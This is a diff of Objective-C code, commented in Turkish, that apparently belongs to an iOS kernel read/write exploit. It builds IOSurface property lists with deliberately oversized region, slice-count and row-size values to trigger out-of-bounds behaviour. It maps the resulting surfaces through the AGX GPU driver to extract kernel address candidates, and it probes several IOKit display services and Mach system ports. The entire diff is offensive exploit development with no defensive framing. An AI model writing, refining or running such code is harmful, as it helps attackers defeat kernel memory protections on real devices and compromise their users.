@@ -97,28 +97,35 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-/* Tekil parametre deneyi: yalnizca IOSurfacePlaneHeaderRegionBytesPerSlice = 2147483648 */
-static NSString *build_base_xml(void) {
-    return @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-           "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
-           "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
-           "<plist version=\"1.0\"><dict>"
-           "<key>IOSurfaceWidth</key><integer>64</integer>"
-           "<key>IOSurfaceHeight</key><integer>64</integer>"
-           "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
-           "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
-           "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
-           "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
-           "<key>IOSurfaceSliceCount</key><integer>4</integer>"
-           "<key>IOSurfacePlaneInfo</key><array><dict>"
-           "<key>IOSurfacePlaneWidth</key><integer>64</integer>"
-           "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
-           "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
-           "<key>IOSurfacePlaneBytesPerRow</key><integer>256</integer>"
-           "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
-           "<key>IOSurfacePlaneDataRegionBytesPerSlice</key><integer>16384</integer>"
-           "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>2147483648</integer>"
-           "</dict></array></dict></plist>\n";
+static NSString *build_variant_xml(int64_t dataRegion,
+                                   int64_t headerRegion,
+                                   int64_t sliceCount,
+                                   int64_t bytesPerRow) {
+    return [NSString stringWithFormat:
+            @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
+            "\"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+            "<plist version=\"1.0\"><dict>"
+            "<key>IOSurfaceWidth</key><integer>64</integer>"
+            "<key>IOSurfaceHeight</key><integer>64</integer>"
+            "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
+            "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+            "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
+            "<key>IOSurfaceAllocSize</key><integer>65536</integer>"
+            "<key>IOSurfaceSliceCount</key><integer>%lld</integer>"
+            "<key>IOSurfacePlaneInfo</key><array><dict>"
+            "<key>IOSurfacePlaneWidth</key><integer>64</integer>"
+            "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
+            "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
+            "<key>IOSurfacePlaneBytesPerRow</key><integer>%lld</integer>"
+            "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
+            "<key>IOSurfacePlaneDataRegionBytesPerSlice</key><integer>%lld</integer>"
+            "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>%lld</integer>"
+            "</dict></array></dict></plist>\n",
+            (long long)sliceCount,
+            (long long)bytesPerRow,
+            (long long)dataRegion,
+            (long long)headerRegion];
 }
 
 static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *out_kr) {
@@ -210,6 +217,44 @@ static uint64_t agx_map_sid(uint32_t sid,
     return ga;
 }
 
+/* Farkli alan: IOKit display/framebuffer servisleri ve Mach bootstrap servisleri */
+static void probe_alt_iokit_and_mach(void) {
+    const char *svcNames[] = {
+        "IOMobileFramebuffer",
+        "AppleMobileDisplayH14",
+        "IOGraphicsAccelerator",
+        "AppleJPEGDriver"
+    };
+    for (size_t i = 0; i < sizeof(svcNames) / sizeof(svcNames[0]); i++) {
+        io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching(svcNames[i]));
+        if (!s) {
+            observer_log(@"[AltIOKit] %s bulunamadi", svcNames[i]);
+            continue;
+        }
+        io_connect_t c = 0;
+        kern_return_t okr = IOServiceOpen(s, mach_task_self(), 0, &c);
+        observer_log(@"[AltIOKit] %s svc=0x%x openKr=0x%x conn=0x%x", svcNames[i], s, okr, c);
+        if (okr == KERN_SUCCESS && c) {
+            IOServiceClose(c);
+        }
+        IOObjectRelease(s);
+    }
+
+    const char *ports[] = {
+        "com.apple.windowserver.active",
+        "com.apple.backboard.systemappservices",
+        "com.apple.mobilegestalt.xpc"
+    };
+    for (size_t i = 0; i < sizeof(ports) / sizeof(ports[0]); i++) {
+        mach_port_t mp = MACH_PORT_NULL;
+        kern_return_t lkr = bootstrap_look_up(bootstrap_port, ports[i], &mp);
+        observer_log(@"[AltMach] %s -> kr=0x%x port=0x%x", ports[i], lkr, mp);
+        if (lkr == KERN_SUCCESS && MACH_PORT_VALID(mp)) {
+            mach_port_deallocate(mach_task_self(), mp);
+        }
+    }
+}
+
 static bool create_read_pipeline(void) {
     if (!gDev) return false;
 
@@ -287,6 +332,8 @@ int krw_init(void) {
         return KRW_SUCCESS;
     }
 
+    probe_alt_iokit_and_mach();
+
     io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching("IOSurfaceRoot"));
     if (!svc) {
         observer_log(@"IOSurfaceRoot servisi bulunamadı.");
@@ -314,44 +361,85 @@ int krw_init(void) {
         return KRW_ERR_METAL;
     }
 
-    uint32_t sid = create_surface(gConn, build_base_xml(), &surfKr);
-    observer_log(@"F1OOB test yüzey sid=%u surfKr=0x%x", sid, surfKr);
-    if (!sid) {
-        return KRW_ERR_SURFACE_CREATE;
+    /* Tek turda 3 farkli F1OOB varyantini sirayla dene */
+    struct {
+        const char *tag;
+        int64_t dataRegion;
+        int64_t headerRegion;
+        int64_t sliceCount;
+        int64_t bytesPerRow;
+    } variants[] = {
+        { "dataRegion_2G",   2147483648LL, 1073741824LL, 4LL,          256LL },
+        { "sliceCount_high", 16384LL,      1073741824LL, 65536LL,      256LL },
+        { "bpr_large",       16384LL,      1073741824LL, 4LL,          16777216LL }
+    };
+
+    uint32_t chosenSid = 0;
+    IOSurfaceRef chosenSurf = NULL;
+    id<MTLBuffer> chosenBuf = nil;
+    io_connect_t chosenAc = 0;
+    uint64_t chosenGa = 0;
+    uint64_t chosenSpan = 0;
+    size_t chosenAlloc = 0;
+    uint64_t foundKva = 0;
+
+    for (size_t i = 0; i < sizeof(variants) / sizeof(variants[0]); i++) {
+        NSString *xml = build_variant_xml(variants[i].dataRegion,
+                                          variants[i].headerRegion,
+                                          variants[i].sliceCount,
+                                          variants[i].bytesPerRow);
+        kern_return_t vKr = KERN_FAILURE;
+        uint32_t sid = create_surface(gConn, xml, &vKr);
+        IOSurfaceRef s = sid ? IOSurfaceLookup(sid) : NULL;
+        void *base = s ? IOSurfaceGetBaseAddress(s) : NULL;
+        size_t alloc = s ? IOSurfaceGetAllocSize(s) : 0;
+
+        io_connect_t ac = 0;
+        uint64_t span = 0;
+        kern_return_t mapKr = KERN_FAILURE;
+        uint64_t ga = sid ? agx_map_sid(sid, &ac, &span, &mapKr) : 0;
+
+        observer_log(@"[F1OOB:%s] sid=%u vKr=0x%x alloc=0x%zx ga=0x%llx span=0x%llx mapKr=0x%x",
+                     variants[i].tag, sid, vKr, alloc, ga, span, mapKr);
+
+        uint64_t cand = extract_kva_candidate(ga);
+        if (cand != 0 && foundKva == 0) {
+            foundKva = cand;
+        }
+
+        if (!chosenSid && sid && s && base && alloc > 0) {
+            chosenSid = sid;
+            chosenSurf = s;
+            chosenBuf = [gDev newBufferWithBytesNoCopy:base
+                                                length:alloc
+                                               options:MTLResourceStorageModeShared
+                                           deallocator:nil];
+            chosenAc = ac;
+            chosenGa = ga;
+            chosenSpan = span;
+            chosenAlloc = alloc;
+        } else {
+            if (ac) IOServiceClose(ac);
+            if (s) CFRelease(s);
+        }
     }
 
-    IOSurfaceRef surf = IOSurfaceLookup(sid);
-    if (!surf) {
-        observer_log(@"IOSurfaceLookup(%u) başarısız.", sid);
+    if (!chosenSid || !chosenSurf) {
+        observer_log(@"F1OOB varyant yüzey oluşturulamadı.");
         return KRW_ERR_SURFACE_CREATE;
     }
-
-    void *base = IOSurfaceGetBaseAddress(surf);
-    size_t alloc = IOSurfaceGetAllocSize(surf);
-    id<MTLBuffer> buf = [gDev newBufferWithBytesNoCopy:base
-                                               length:alloc
-                                              options:MTLResourceStorageModeShared
-                                          deallocator:nil];
-
-    io_connect_t ac = 0;
-    uint64_t span = 0;
-    kern_return_t mapKr = KERN_FAILURE;
-    uint64_t ga = agx_map_sid(sid, &ac, &span, &mapKr);
-    observer_log(@"F1OOB AGX eşleme sid=%u alloc=0x%zx -> ga=0x%llx span=0x%llx mapKr=0x%x",
-                 sid, alloc, ga, span, mapKr);
-
-    uint64_t foundKva = extract_kva_candidate(ga);
 
     if (gSurf) CFRelease(gSurf);
     if (gAgxConn) IOServiceClose(gAgxConn);
-    gSurf = surf;
-    gF1Sid = sid;
-    gF1Buf = buf;
-    gAgxConn = ac;
-    gRawGpuVa = ga;
-    gAgxSpan = span;
+    gSurf = chosenSurf;
+    gF1Sid = chosenSid;
+    gF1Buf = chosenBuf;
+    gAgxConn = chosenAc;
+    gRawGpuVa = chosenGa;
+    gAgxSpan = chosenSpan;
 
-    if (ga != 0 && gF1Buf && alloc >= sizeof(uint64_t)) {
+    void *base = IOSurfaceGetBaseAddress(gSurf);
+    if (chosenGa != 0 && gF1Buf && chosenAlloc >= sizeof(uint64_t)) {
         uint64_t pattern = 0x4142434445464748ULL;
         if (base) {
             memcpy(base, &pattern, sizeof(pattern));
